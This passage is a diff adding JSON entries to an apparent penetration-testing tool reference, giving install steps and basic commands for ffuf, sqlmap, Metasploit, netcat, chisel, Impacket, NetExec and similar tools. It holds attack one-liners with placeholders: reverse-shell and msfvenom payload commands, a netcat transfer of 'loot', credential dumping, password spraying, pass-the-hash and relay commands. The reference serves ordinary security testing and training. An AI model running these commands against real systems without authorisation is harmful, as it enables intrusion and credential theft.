+      "interfacing": "Everything after `--` is handed to Nmap verbatim, so RustScan is effectively a fast front-end for Nmap's enumeration. Adjust --ulimit on systems that cap open file descriptors. Config lives in ~/.rustscan.toml.",
+      "docs": [
+        {
+          "name": "RustScan wiki",
+          "url": "https://github.com/RustScan/RustScan/wiki"
+        }
+      ]
+    },
+    {
+      "id": "ffuf",
+      "name": "ffuf",
+      "url": "https://github.com/ffuf/ffuf",
+      "icon": "lucide:scan-search",
+      "category": "web",
+      "summary": "A fast web fuzzer for content discovery, parameter fuzzing, vhost brute-forcing and auth testing via the FUZZ keyword.",
+      "install": "Arch: `yay -S ffuf` (AUR) or `go install github.com/ffuf/ffuf/v2@latest`. Kali/Debian: `sudo apt install ffuf`.",
+      "basics": [
+        {
+          "title": "Directory/file discovery",
+          "command": "ffuf -u http://<target>/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt"
+        },
+        {
+          "title": "Match by extension",
+          "command": "ffuf -u http://<target>/FUZZ -w wordlist.txt -e .php,.txt,.bak"
+        },
+        {
+          "title": "Virtual-host fuzzing",
+          "command": "ffuf -u http://<target>/ -H 'Host: FUZZ.<target>' -w subdomains.txt -fs 0"
+        },
+        {
+          "title": "GET parameter discovery",
+          "command": "ffuf -u 'http://<target>/page?FUZZ=1' -w params.txt -fw 42"
+        },
+        {
+          "title": "POST body / login fuzzing",
+          "command": "ffuf -u http://<target>/login -X POST -d 'user=admin&pass=FUZZ' -w rockyou.txt -fc 401"
+        },
+        {
+          "title": "Filter/match by status, size, words, lines",
+          "command": "ffuf -u http://<target>/FUZZ -w wl.txt -mc 200,301 -fs 1234"
+        },
+        {
+          "title": "Recursion",
+          "command": "ffuf -u http://<target>/FUZZ -w wl.txt -recursion -recursion-depth 2"
+        }
+      ],
+      "interfacing": "Use -fc/-fs/-fw/-fl to filter noise and -mc to match; calibrate with -ac for auto-filtering. Output JSON with -o out.json -of json to feed other tools. Route through Burp with `-x http://127.0.0.1:8080`. SecLists is the standard wordlist source.",
+      "docs": [
+        {
+          "name": "ffuf wiki",
+          "url": "https://github.com/ffuf/ffuf/wiki"
+        }
+      ]
+    },
+    {
+      "id": "feroxbuster",
+      "name": "feroxbuster",
+      "url": "https://github.com/epi052/feroxbuster",
+      "icon": "lucide:folder-search",
+      "category": "web",
+      "summary": "A fast, recursive content-discovery tool written in Rust, with sensible recursion and extraction of links from responses.",
+      "install": "Arch: `yay -S feroxbuster` (AUR, also feroxbuster-bin). Kali/Debian: `sudo apt install feroxbuster`.",
+      "basics": [
+        {
+          "title": "Recursive scan",
+          "command": "feroxbuster -u http://<target>"
+        },
+        {
+          "title": "With wordlist and extensions",
+          "command": "feroxbuster -u http://<target> -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,txt,html"
+        },
+        {
+          "title": "Filter by status/size/words",
+          "command": "feroxbuster -u http://<target> -C 404,403 -S 0"
+        },
+        {
+          "title": "Control recursion depth",
+          "command": "feroxbuster -u http://<target> --depth 2"
+        },
+        {
+          "title": "Extract links from responses",
+          "command": "feroxbuster -u http://<target> --extract-links"
+        }
+      ],
+      "interfacing": "Supports a config file (ferox-config.toml) for persistent defaults, resumes scans with --resume-from, and proxies via --proxy http://127.0.0.1:8080. Output with -o for later parsing. Auto-filters wildcard responses.",
+      "docs": [
+        {
+          "name": "feroxbuster docs",
+          "url": "https://epi052.github.io/feroxbuster-docs/"
+        }
+      ]
+    },
+    {
+      "id": "gobuster",
+      "name": "Gobuster",
+      "url": "https://github.com/OJ/gobuster",
+      "icon": "si:go",
+      "category": "web",
+      "summary": "A brute-forcing tool for directories/files, DNS subdomains, vhosts and S3 buckets, with a mode per target type.",
+      "install": "Arch: `sudo pacman -S gobuster`. Kali/Debian: `sudo apt install gobuster`.",
+      "basics": [
+        {
+          "title": "Directory mode",
+          "command": "gobuster dir -u http://<target> -w /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt"
+        },
+        {
+          "title": "With extensions and status filtering",
+          "command": "gobuster dir -u http://<target> -w wl.txt -x php,txt -b 404,403"
+        },
+        {
+          "title": "DNS subdomain mode",
+          "command": "gobuster dns -d <domain> -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt"
+        },
+        {
+          "title": "Vhost mode",
+          "command": "gobuster vhost -u http://<target> -w subdomains.txt --append-domain"
+        },
+        {
+          "title": "Through a proxy",
+          "command": "gobuster dir -u http://<target> -w wl.txt --proxy http://127.0.0.1:8080"
+        }
+      ],
+      "interfacing": "Pick the mode (dir/dns/vhost/s3/fuzz) matching the target; output to a file with -o. Simpler than ffuf but very fast and reliable for straightforward brute-forcing. Pair with SecLists wordlists.",
+      "docs": [
+        {
+          "name": "Gobuster README",
+          "url": "https://github.com/OJ/gobuster"
+        }
+      ]
+    },
+    {
+      "id": "burpsuite",
+      "name": "Burp Suite",
+      "url": "https://portswigger.net/burp",
+      "icon": "si:burpsuite",
+      "category": "web",
+      "summary": "The industry-standard intercepting web proxy and testing platform: intercept, repeat, fuzz and analyse HTTP(S) traffic, with an extension ecosystem.",
+      "install": "Arch: `yay -S burpsuite` (AUR) or download the installer from PortSwigger. Kali/Debian: ships pre-installed (`burpsuite`).",
+      "basics": [
+        {
+          "title": "Proxy listener",
+          "command": "# default listener 127.0.0.1:8080",
+          "note": "Point your browser (or ffuf -x) at this and install Burp's CA cert for HTTPS."
+        },
+        {
+          "title": "Intercept and edit requests",
+          "command": "# Proxy > Intercept is on; forward/drop/edit each request"
+        },
+        {
+          "title": "Replay a request",
+          "command": "# Right-click > Send to Repeater, then edit and Send"
+        },
+        {
+          "title": "Fuzz a parameter",
+          "command": "# Send to Intruder, set payload positions, choose payload set"
+        },
+        {
+          "title": "Decode/encode data",
+          "command": "# Decoder / Inspector for URL, base64, hex, hashing"
+        }
+      ],
+      "interfacing": "Browser or CLI tools proxy through 127.0.0.1:8080; set `export HTTP_PROXY=http://127.0.0.1:8080 HTTPS_PROXY=http://127.0.0.1:8080` to route other clients. Install Burp's CA to intercept TLS. Extend via the BApp Store and the Montoya API (Java) or Python extensions. The embedded Chromium browser avoids host proxy setup.",
+      "docs": [
+        {
+          "name": "Burp documentation",
+          "url": "https://portswigger.net/burp/documentation"
+        }
+      ]
+    },
+    {
+      "id": "zap-caido",
+      "name": "OWASP ZAP / Caido",
+      "url": "https://www.zaproxy.org",
+      "icon": "si:owasp",
+      "category": "web",
+      "summary": "Two strong alternatives to Burp: OWASP ZAP is a free/open-source intercepting proxy and active scanner; Caido is a fast, modern Rust-based proxy with a clean workflow.",
+      "install": "ZAP - Arch: `sudo pacman -S zaproxy`; Kali/Debian: `sudo apt install zaproxy`. Caido - download from caido.io or `yay -S caido-desktop` (AUR).",
+      "basics": [
+        {
+          "title": "ZAP automated scan (headless)",
+          "command": "zap.sh -cmd -quickurl http://<target> -quickout /tmp/zap.html"
+        },
+        {
+          "title": "ZAP proxy listener",
+          "command": "# default 127.0.0.1:8080, import the ZAP root CA for HTTPS"
+        },
+        {
+          "title": "ZAP spider + active scan",
+          "command": "# right-click site > Attack > Spider, then Active Scan"
+        },
+        {
+          "title": "Caido - start and set browser proxy",
+          "command": "# Caido proxy defaults to 127.0.0.1:8080; use its Replay tab like Burp Repeater"
+        }
+      ],
+      "interfacing": "ZAP exposes a full REST API and `zap.sh -daemon` for CI automation, plus add-ons from the Marketplace. Caido has a Workflow/plugin system and a hosted/instance model. Both act as the same kind of man-in-the-middle proxy as Burp - point clients at 127.0.0.1:8080 and trust their CA.",
+      "docs": [
+        {
+          "name": "ZAP docs",
+          "url": "https://www.zaproxy.org/docs/"
+        },
+        {
+          "name": "Caido docs",
+          "url": "https://docs.caido.io/"
+        }
+      ]
+    },
+    {
+      "id": "sqlmap",
+      "name": "sqlmap",
+      "url": "https://sqlmap.org",
+      "icon": "lucide:database",
+      "category": "web",
+      "summary": "An automated SQL injection detection and exploitation tool supporting many DBMSes, from boolean/time-based blind to full DB dump and OS shell.",
+      "install": "Arch: `sudo pacman -S sqlmap`. Kali/Debian: `sudo apt install sqlmap`.",
+      "basics": [
+        {
+          "title": "Test a URL parameter",
+          "command": "sqlmap -u 'http://<target>/item?id=1' --batch"
+        },
+        {
+          "title": "From a saved Burp request",
+          "command": "sqlmap -r request.txt --batch",
+          "note": "Capture the request in Burp, save it, and let sqlmap target the injectable param."
+        },
+        {
+          "title": "Enumerate databases",
+          "command": "sqlmap -r request.txt --dbs"
+        },
+        {
+          "title": "Dump a table",
+          "command": "sqlmap -r request.txt -D <db> -T users --dump"
+        },
+        {
+          "title": "Target a specific parameter",
+          "command": "sqlmap -u '<url>' -p id --level 5 --risk 3"
+        },
+        {
+          "title": "Get an OS shell (when possible)",
+          "command": "sqlmap -r request.txt --os-shell"
+        },
+        {
+          "title": "Route through Burp",
+          "command": "sqlmap -r request.txt --proxy http://127.0.0.1:8080"
+        }
+      ],
+      "interfacing": "Feed it a raw request file (-r) captured from Burp for accurate headers/cookies. Tune --level and --risk to widen tests, --technique to restrict injection types, and --tamper for WAF evasion scripts. Avoid blasting --level 5 --risk 3 by default; it is noisy and slow.",
+      "docs": [
+        {
+          "name": "sqlmap wiki",
+          "url": "https://github.com/sqlmapproject/sqlmap/wiki/Usage"
+        }
+      ]
+    },
+    {
+      "id": "nuclei",
+      "name": "Nuclei",
+      "url": "https://github.com/projectdiscovery/nuclei",
+      "icon": "lucide:target",
+      "category": "web",
+      "summary": "A template-driven vulnerability scanner from ProjectDiscovery that checks targets against a large, community-maintained library of YAML templates (CVEs, misconfigs, exposures).",
+      "install": "Arch: `yay -S nuclei` or `nuclei-bin` (AUR); or `go install github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest`.",
+      "basics": [
+        {
+          "title": "Update templates",
+          "command": "nuclei -update-templates"
+        },
+        {
+          "title": "Scan a target",
+          "command": "nuclei -u https://<target>"
+        },
+        {
+          "title": "Scan a list of hosts",
+          "command": "nuclei -l hosts.txt"
+        },
+        {
+          "title": "Run specific tags/severity",
+          "command": "nuclei -u https://<target> -tags cve -severity critical,high"
+        },
+        {
+          "title": "Run one template/dir",
+          "command": "nuclei -u https://<target> -t http/cves/"
+        },
+        {
+          "title": "JSON output for piping",
+          "command": "nuclei -l hosts.txt -jsonl -o results.jsonl"
+        }
+      ],
+      "interfacing": "Pipes cleanly: `subfinder -d example.com | httpx | nuclei`. JSONL output (-jsonl) feeds dashboards and triage scripts. Write custom YAML templates for app-specific checks. Respect scope and rate limits (-rl) on real targets.",
+      "docs": [
+        {
+          "name": "Nuclei documentation",
+          "url": "https://docs.projectdiscovery.io/tools/nuclei/overview"
+        }
+      ]
+    },
+    {
+      "id": "httpx",
+      "name": "httpx",
+      "url": "https://github.com/projectdiscovery/httpx",
+      "icon": "lucide:globe",
+      "category": "recon",
+      "summary": "A fast, multi-purpose HTTP probing tool from ProjectDiscovery: identifies live web servers, titles, status codes, technologies and more across large host lists.",
+      "install": "Arch: `yay -S httpx-bin` (AUR); or `go install github.com/projectdiscovery/httpx/cmd/httpx@latest`.",
+      "basics": [
+        {
+          "title": "Probe a host list",
+          "command": "httpx -l hosts.txt"
+        },
+        {
+          "title": "Show status, title, tech",
+          "command": "httpx -l hosts.txt -sc -title -tech-detect"
+        },
+        {
+          "title": "Follow redirects + content length",
+          "command": "httpx -l hosts.txt -fr -cl"
+        },
+        {
+          "title": "Filter by status code",
+          "command": "httpx -l hosts.txt -mc 200,302"
+        },
+        {
+          "title": "JSON output",
+          "command": "httpx -l hosts.txt -json -o live.json"
+        }
+      ],
+      "interfacing": "Core of the ProjectDiscovery pipeline: `subfinder -d example.com | httpx -silent | nuclei`. Note the name clash with the Python httpx library - this is the Go web prober. Chain its live-host output into screenshotting or scanning tools.",
+      "docs": [
+        {
+          "name": "httpx docs",
+          "url": "https://docs.projectdiscovery.io/tools/httpx/overview"
+        }
+      ]
+    },
+    {
+      "id": "subfinder",
+      "name": "subfinder",
+      "url": "https://github.com/projectdiscovery/subfinder",
+      "icon": "lucide:globe",
+      "category": "recon",
+      "summary": "A passive subdomain enumeration tool that aggregates results from many online sources using API keys you configure.",
+      "install": "Arch: `yay -S subfinder` or `subfinder-bin` (AUR); or `go install github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest`.",
+      "basics": [
+        {
+          "title": "Enumerate a domain",
+          "command": "subfinder -d example.com"
+        },
+        {
+          "title": "Silent output for piping",
+          "command": "subfinder -d example.com -silent"
+        },
+        {
+          "title": "Multiple domains",
+          "command": "subfinder -dL domains.txt -o subs.txt"
+        },
+        {
+          "title": "Only sources with results, all sources",
+          "command": "subfinder -d example.com -all"
+        }
+      ],
+      "interfacing": "Add API keys in $HOME/.config/subfinder/provider-config.yaml to unlock more sources. Pipe straight into httpx then nuclei. Passive only - combine with active resolution (dnsx) and brute-forcing for full coverage.",
+      "docs": [
+        {
+          "name": "subfinder docs",
+          "url": "https://docs.projectdiscovery.io/tools/subfinder/overview"
+        }
+      ]
+    },
+    {
+      "id": "amass",
+      "name": "OWASP Amass",
+      "url": "https://github.com/owasp-amass/amass",
+      "icon": "lucide:network",
+      "category": "recon",
+      "summary": "An in-depth attack-surface mapping and asset-discovery tool combining passive sources with active DNS techniques to build a graph of an organisation's footprint.",
+      "install": "Arch: `yay -S amass` (AUR); or `go install github.com/owasp-amass/amass/v4/...@master`. Kali/Debian: `sudo apt install amass`.",
+      "basics": [
+        {
+          "title": "Passive enumeration",
+          "command": "amass enum -passive -d example.com"
+        },
+        {
+          "title": "Active enumeration",
+          "command": "amass enum -active -d example.com"
+        },
+        {
+          "title": "Brute-force subdomains",
+          "command": "amass enum -brute -d example.com"
+        },
+        {
+          "title": "Query the local graph DB",
+          "command": "amass db -names -d example.com"
+        }
+      ],
+      "interfacing": "Stores results in a local graph database you can query with `amass db`. Configure data sources and API keys in its config.yaml. Heavier and slower than subfinder but broader; use passive mode when you must stay quiet.",
+      "docs": [
+        {
+          "name": "Amass user guide",
+          "url": "https://github.com/owasp-amass/amass/blob/master/doc/user_guide.md"
+        }
+      ]
+    },
+    {
+      "id": "whatweb",
+      "name": "WhatWeb",
+      "url": "https://github.com/urbanadventurer/WhatWeb",
+      "icon": "lucide:globe",
+      "category": "recon",
+      "summary": "A web technology fingerprinter that identifies CMSes, frameworks, servers, analytics and versions from HTTP responses.",
+      "install": "Arch: `yay -S whatweb` (AUR). Kali/Debian: `sudo apt install whatweb`.",
+      "basics": [
+        {
+          "title": "Fingerprint a site",
+          "command": "whatweb http://<target>"
+        },
+        {
+          "title": "Verbose/aggressive level",
+          "command": "whatweb -a 3 http://<target>"
+        },
+        {
+          "title": "Scan a list",
+          "command": "whatweb -i hosts.txt"
+        },
+        {
+          "title": "Log results as JSON",
+          "command": "whatweb --log-json=out.json http://<target>"
+        }
+      ],
+      "interfacing": "Aggression level (-a 1..4) trades stealth for depth; level 3+ sends extra requests. JSON/XML logs feed asset inventories. Quick first pass before choosing CMS-specific tools (e.g. wpscan when it flags WordPress).",
+      "docs": [
+        {
+          "name": "WhatWeb README",
+          "url": "https://github.com/urbanadventurer/WhatWeb"
+        }
+      ]
+    },
+    {
+      "id": "nikto",
+      "name": "Nikto",
+      "url": "https://github.com/sullo/nikto",
+      "icon": "lucide:bug",
+      "category": "web",
+      "summary": "A classic web-server scanner that checks for dangerous files, outdated software, misconfigurations and common issues. Noisy but fast for a first look.",
+      "install": "Arch: `sudo pacman -S nikto`. Kali/Debian: `sudo apt install nikto`.",
+      "basics": [
+        {
+          "title": "Basic scan",
+          "command": "nikto -h http://<target>"
+        },
+        {
+          "title": "Specify port/SSL",
+          "command": "nikto -h <target> -p 443 -ssl"
+        },
+        {
+          "title": "Tune checks",
+          "command": "nikto -h http://<target> -Tuning 123b"
+        },
+        {
+          "title": "Save report",
+          "command": "nikto -h http://<target> -o report.html -Format htm"
+        },
+        {
+          "title": "Through a proxy",
+          "command": "nikto -h http://<target> -useproxy http://127.0.0.1:8080"
+        }
+      ],
+      "interfacing": "Proxy through Burp with -useproxy to log/replay findings. -Tuning selects which check classes run. Very noisy - not for stealth; good for CTF/lab boxes and quick coverage.",
+      "docs": [
+        {
+          "name": "Nikto wiki",
+          "url": "https://github.com/sullo/nikto/wiki"
+        }
+      ]
+    },
+    {
+      "id": "wpscan",
+      "name": "WPScan",
+      "url": "https://github.com/wpscanteam/wpscan",
+      "icon": "si:wordpress",
+      "category": "web",
+      "summary": "A WordPress security scanner that enumerates plugins, themes, users and known vulnerabilities, with an optional vulnerability database API.",
+      "install": "Arch: `yay -S wpscan` (AUR, Ruby gem). Kali/Debian: `sudo apt install wpscan` or `gem install wpscan`.",
+      "basics": [
+        {
+          "title": "Enumerate plugins/themes/users",
+          "command": "wpscan --url http://<target> -e ap,at,u"
+        },
+        {
+          "title": "Aggressive plugin detection",
+          "command": "wpscan --url http://<target> -e ap --plugins-detection aggressive"
+        },
+        {
+          "title": "Use the vuln database API",
+          "command": "wpscan --url http://<target> --api-token <TOKEN>"
+        },
+        {
+          "title": "Password-attack a user",
+          "command": "wpscan --url http://<target> -U admin -P /usr/share/wordlists/rockyou.txt"
+        }
+      ],
+      "interfacing": "Register for a free WPScan API token to get CVE data for detected plugin/theme versions. Enumeration flags: ap/at (all plugins/themes), u (users), vp (vulnerable plugins). Pair with whatweb to confirm WordPress first.",
+      "docs": [
+        {
+          "name": "WPScan docs",
+          "url": "https://github.com/wpscanteam/wpscan#usage"
+        }
+      ]
+    },
+    {
+      "id": "metasploit",
+      "name": "Metasploit Framework",
+      "url": "https://github.com/rapid7/metasploit-framework",
+      "icon": "si:metasploit",
+      "category": "exploitation",
+      "summary": "The dominant exploitation framework: a vast module library (exploits, auxiliary, post), payload generation via msfvenom, session/handler management and a scripting/automation layer.",
+      "install": "Arch: `sudo pacman -S metasploit`. Kali/Debian: `sudo apt install metasploit-framework`.",
+      "basics": [
+        {
+          "title": "Initialise the database",
+          "command": "sudo msfdb init",
+          "note": "Enables workspaces, hosts/services tracking and faster search."
+        },
+        {
+          "title": "Start the console",
+          "command": "msfconsole -q"
+        },
+        {
+          "title": "Search and use a module",
+          "command": "search type:exploit platform:windows smb"
+        },
+        {
+          "title": "Configure and run",
+          "command": "use exploit/...; set RHOSTS <ip>; set LHOST <ip>; run"
+        },
+        {
+          "title": "Multi/handler for a payload",
+          "command": "use exploit/multi/handler; set payload windows/x64/meterpreter/reverse_tcp; run"
+        },
+        {
+          "title": "Generate a Windows payload",
+          "command": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ip> LPORT=4444 -f exe -o shell.exe"
+        },
+        {
+          "title": "Generate a Linux ELF payload",
+          "command": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=<ip> LPORT=4444 -f elf -o shell.elf"
+        },
+        {
+          "title": "Automate with a resource script",
+          "command": "msfconsole -q -r setup.rc"
+        }
+      ],
+      "interfacing": "msfdb provides a Postgres backend and workspaces; import Nmap XML with `db_import`. Automate via .rc resource scripts, or drive it programmatically over RPC (`msfrpcd`) using the pymetasploit3 Python library. Sessions can be upgraded (`sessions -u`) to Meterpreter; post modules run against live sessions.",
+      "docs": [
+        {
+          "name": "Metasploit docs",
+          "url": "https://docs.metasploit.com/"
+        },
+        {
+          "name": "msfvenom",
+          "url": "https://docs.metasploit.com/docs/using-metasploit/basics/how-to-use-msfvenom.html"
+        }
+      ]
+    },
+    {
+      "id": "searchsploit",
+      "name": "searchsploit (Exploit-DB)",
+      "url": "https://gitlab.com/exploit-database/exploitdb",
+      "icon": "lucide:search",
+      "category": "exploitation",
+      "summary": "A local command-line search over the Exploit-DB archive, letting you find, read and copy public exploits offline.",
+      "install": "Arch: `sudo pacman -S exploitdb`. Kali/Debian: `sudo apt install exploitdb`.",
+      "basics": [
+        {
+          "title": "Search",
+          "command": "searchsploit apache 2.4"
+        },
+        {
+          "title": "Copy an exploit locally",
+          "command": "searchsploit -m <path/id>"
+        },
+        {
+          "title": "Show the exploit path/examine",
+          "command": "searchsploit -x <path/id>"
+        },
+        {
+          "title": "Update the local DB",
+          "command": "searchsploit -u"
+        },
+        {
+          "title": "Search via Nmap XML",
+          "command": "searchsploit --nmap scan.xml"
+        }
+      ],
+      "interfacing": "Feed Nmap XML output with --nmap to auto-search detected services. -m copies the exploit into the current directory for editing. Always read and adapt public exploits (offsets, IPs, payloads) before running.",
+      "docs": [
+        {
+          "name": "searchsploit manual",
+          "url": "https://www.exploit-db.com/searchsploit"
+        }
+      ]
+    },
+    {
+      "id": "netcat-socat",
+      "name": "netcat / socat / pwncat-cs",
+      "url": "http://www.dest-unreach.org/socat/",
+      "icon": "lucide:cable",
+      "category": "exploitation",
+      "summary": "Core TCP/UDP plumbing: netcat for quick listeners and reverse shells, socat for robust, encrypted and bidirectional relays, and pwncat-cs for an upgraded post-exploitation shell handler.",
+      "install": "Arch: `sudo pacman -S openbsd-netcat socat` and `pipx install pwncat-cs`. Kali/Debian: `sudo apt install netcat-traditional socat` and `pipx install pwncat-cs`.",
+      "basics": [
+        {
+          "title": "Listener (catch a reverse shell)",
+          "command": "nc -lvnp 4444"
+        },
+        {
+          "title": "Connect out (bind/reverse)",
+          "command": "nc <ip> 4444 -e /bin/bash",
+          "note": "-e is only in some nc builds; use the mkfifo variant otherwise."
+        },
+        {
+          "title": "Stabilise a shell (socat both sides)",
+          "command": "socat file:`tty`,raw,echo=0 tcp-listen:4444"
+        },
+        {
+          "title": "socat encrypted listener",
+          "command": "socat OPENSSL-LISTEN:4444,cert=server.pem,verify=0 -"
+        },
+        {
+          "title": "pwncat-cs listener with auto-upgrade",
+          "command": "pwncat-cs -lp 4444"
+        },
+        {
+          "title": "Transfer a file with nc",
+          "command": "nc -lvnp 9001 > loot.tar  # sender: nc <ip> 9001 < loot.tar"
+        }
+      ],
+      "interfacing": "socat gives fully-interactive, TLS-capable tunnels where nc is fragile. pwncat-cs auto-stabilises shells, provides a local/remote file browser, persistence and privesc helpers. Standard shell-upgrade trick after catching a nc shell: `python3 -c 'import pty;pty.spawn(\"/bin/bash\")'` then background and `stty raw -echo; fg`.",
+      "docs": [
+        {
+          "name": "socat man page",
+          "url": "http://www.dest-unreach.org/socat/doc/socat.html"
+        },
+        {
+          "name": "pwncat-cs docs",
+          "url": "https://pwncat.readthedocs.io/"
+        }
+      ]
+    },
+    {
+      "id": "chisel",
+      "name": "Chisel",
+      "url": "https://github.com/jpillora/chisel",
+      "icon": "lucide:waypoints",
+      "category": "post-exploitation",
+      "summary": "A fast TCP/UDP tunnel over HTTP, secured by SSH, used to pivot and port-forward through a compromised host when you have no native tunnelling.",
+      "install": "Arch: `yay -S chisel` (AUR); or `go install github.com/jpillora/chisel@latest`. Single static binary, easy to drop on targets.",
+      "basics": [
+        {
+          "title": "Server (attacker) with reverse + SOCKS",
+          "command": "chisel server -p 8080 --reverse"
+        },
+        {
+          "title": "Client reverse SOCKS proxy",
+          "command": "chisel client <attacker>:8080 R:socks",
+          "note": "Opens a SOCKS5 proxy on the server at 127.0.0.1:1080 tunnelled through the target."
+        },
+        {
+          "title": "Reverse port-forward a remote service",
+          "command": "chisel client <attacker>:8080 R:3389:10.0.0.5:3389"
+        },
+        {
+          "title": "Local port-forward",
+          "command": "chisel client <attacker>:8080 1433:10.0.0.9:1433"
+        }
+      ],
+      "interfacing": "Pair the reverse SOCKS proxy with proxychains to run normal tools through the pivot. Match client/server versions to avoid protocol mismatches. The single static binary drops easily onto Linux/Windows targets.",
+      "docs": [
+        {
+          "name": "Chisel README",
+          "url": "https://github.com/jpillora/chisel"
+        }
+      ]
+    },
+    {
+      "id": "ligolo-ng",
+      "name": "Ligolo-ng",
+      "url": "https://github.com/nicocha30/ligolo-ng",
+      "icon": "lucide:route",
+      "category": "post-exploitation",
+      "summary": "A modern tunnelling/pivoting tool that gives you a TUN interface on the attacker side, so you reach internal networks with normal routing - no proxychains needed.",
+      "install": "Arch: `yay -S ligolo-ng` (AUR); or download the proxy+agent release binaries from GitHub.",
+      "basics": [
+        {
+          "title": "Start the proxy (attacker)",
+          "command": "./proxy -selfcert"
+        },
+        {
+          "title": "Create the tun interface (in the console)",
+          "command": "interface_create --name ligolo"
+        },
+        {
+          "title": "Run the agent on the target",
+          "command": "./agent -connect <attacker>:11601 -ignore-cert"
+        },
+        {
+          "title": "Select the session",
+          "command": "session"
+        },
+        {
+          "title": "Add a route to the internal subnet",
+          "command": "interface_add_route --name ligolo --route 10.10.20.0/24"
+        },
+        {
+          "title": "Start the tunnel",
+          "command": "tunnel_start --tun ligolo"
+        }
+      ],
+      "interfacing": "Once the route is added and the tunnel started, all your local tools reach the internal network transparently over the ligolo interface - no SOCKS/proxychains wrapping. Use -ignore-cert only in labs; validate the self-signed fingerprint on real engagements. listener/agent-side forwards expose attacker services into the target network.",
+      "docs": [
+        {
+          "name": "Ligolo-ng docs",
+          "url": "https://docs.ligolo.ng/"
+        }
+      ]
+    },
+    {
+      "id": "proxychains",
+      "name": "proxychains-ng",
+      "url": "https://github.com/rofl0r/proxychains-ng",
+      "icon": "lucide:waypoints",
+      "category": "post-exploitation",
+      "summary": "Forces arbitrary TCP connections of a program through a chain of SOCKS/HTTP proxies, so non-proxy-aware tools can traverse a pivot.",
+      "install": "Arch: `sudo pacman -S proxychains-ng`. Kali/Debian: `sudo apt install proxychains4`.",
+      "basics": [
+        {
+          "title": "Edit the proxy list",
+          "command": "sudoedit /etc/proxychains.conf  # add: socks5 127.0.0.1 1080"
+        },
+        {
+          "title": "Run a tool through the chain",
+          "command": "proxychains4 nmap -sT -Pn -p 445 10.10.20.5"
+        },
+        {
+          "title": "Through to RDP/other clients",
+          "command": "proxychains4 xfreerdp /v:10.10.20.5"
+        },
+        {
+          "title": "Quiet mode",
+          "command": "proxychains4 -q curl http://10.10.20.5"
+        }
+      ],
+      "interfacing": "Pairs with a SOCKS proxy from chisel/ligolo/ssh -D. Use TCP connect scans (-sT) and -Pn through proxies; SYN scans and ICMP won't traverse SOCKS. proxy_dns and strict_chain/dynamic_chain settings live in the conf file.",
+      "docs": [
+        {
+          "name": "proxychains-ng README",
+          "url": "https://github.com/rofl0r/proxychains-ng"
+        }
+      ]
+    },
+    {
+      "id": "impacket",
+      "name": "Impacket",
+      "url": "https://github.com/fortra/impacket",
+      "icon": "lucide:network",
+      "category": "active-directory",
+      "summary": "A Python toolkit of low-level network-protocol implementations and ready-to-use scripts for SMB/MSRPC/Kerberos - remote execution, credential dumping, relaying and ticket attacks against Windows/AD.",
+      "install": "Arch: `sudo pacman -S impacket`. Otherwise `pipx install impacket`. Scripts are prefixed `impacket-` on Kali.",
+      "basics": [
+        {
+          "title": "Remote exec (SMB)",
+          "command": "impacket-psexec '<domain>/<user>:<pass>@<ip>'"
+        },
+        {
+          "title": "Quieter WMI exec",
+          "command": "impacket-wmiexec '<domain>/<user>:<pass>@<ip>'"
+        },
+        {
+          "title": "Dump secrets remotely",
+          "command": "impacket-secretsdump '<domain>/<user>:<pass>@<ip>'"
+        },
+        {
+          "title": "Kerberoast (request SPN tickets)",
+          "command": "impacket-GetUserSPNs -request '<domain>/<user>:<pass>'"
+        },
+        {
+          "title": "AS-REP roast",
+          "command": "impacket-GetNPUsers '<domain>/' -usersfile users.txt -no-pass"
+        },
+        {
+          "title": "Pass-the-hash",
+          "command": "impacket-psexec -hashes :<NTLM> '<domain>/<user>@<ip>'"
+        },
+        {
+          "title": "SMB relay server",
+          "command": "impacket-ntlmrelayx -tf targets.txt -smb2support"
+        }
+      ],
+      "interfacing": "Scripts accept the `domain/user:password@host` target syntax and -hashes for pass-the-hash, -k/-no-pass for Kerberos (with a KRB5CCNAME ccache). ntlmrelayx pairs with Responder (disable Responder's SMB/HTTP servers first). Output feeds hashcat (roasted tickets) and secretsdump feeds credential reuse.",
+      "docs": [
+        {
+          "name": "Impacket examples",
+          "url": "https://github.com/fortra/impacket/tree/master/examples"
+        }
+      ]
+    },
+    {
+      "id": "netexec",
+      "name": "NetExec (nxc)",
+      "url": "https://github.com/Pennyw0rth/NetExec",
+      "icon": "lucide:network",
+      "category": "active-directory",
+      "summary": "The maintained successor to CrackMapExec: a swiss-army knife for sweeping SMB/WinRM/LDAP/MSSQL/RDP/SSH across a network to validate creds, enumerate, and run post-exploitation modules. The command is `nxc`.",
+      "install": "Arch: `yay -S netexec` (AUR); or `pipx install netexec`.",
+      "basics": [
+        {
+          "title": "Spray creds over SMB",
+          "command": "nxc smb 10.10.10.0/24 -u user -p 'Password1'"
+        },
+        {
+          "title": "Pass-the-hash check",
+          "command": "nxc smb <ip> -u Administrator -H <NTLM>"
+        },
+        {
+          "title": "Enumerate shares",
+          "command": "nxc smb <ip> -u user -p pass --shares"
+        },
+        {
+          "title": "Dump SAM/LSA",
+          "command": "nxc smb <ip> -u Administrator -p pass --sam --lsa"
+        },
+        {
+          "title": "LDAP: kerberoast / asreproast",
+          "command": "nxc ldap <ip> -u user -p pass --kerberoasting out.txt"
+        },
+        {
+          "title": "WinRM exec",
+          "command": "nxc winrm <ip> -u user -p pass -x 'whoami'"
+        },
+        {
+          "title": "Password policy",
+          "command": "nxc smb <ip> -u user -p pass --pass-pol"
+        }
+      ],
+      "interfacing": "Stores results in a per-protocol database (`nxc smb --help`); credentials marked Pwn3d! mean admin. Modules via `-M` (e.g. -M spider_plus). Feed hashes to hashcat and feed confirmed creds back into BloodHound/Impacket. Replaces the deprecated `crackmapexec`/`cme` command.",
+      "docs": [
+        {
+          "name": "NetExec wiki",
+          "url": "https://www.netexec.wiki/"
+        }
+      ]
+    },
+    {
+      "id": "bloodhound",
+      "name": "BloodHound CE",
+      "url": "https://github.com/SpecterOps/BloodHound",
+      "icon": "lucide:workflow",
+      "category": "active-directory",
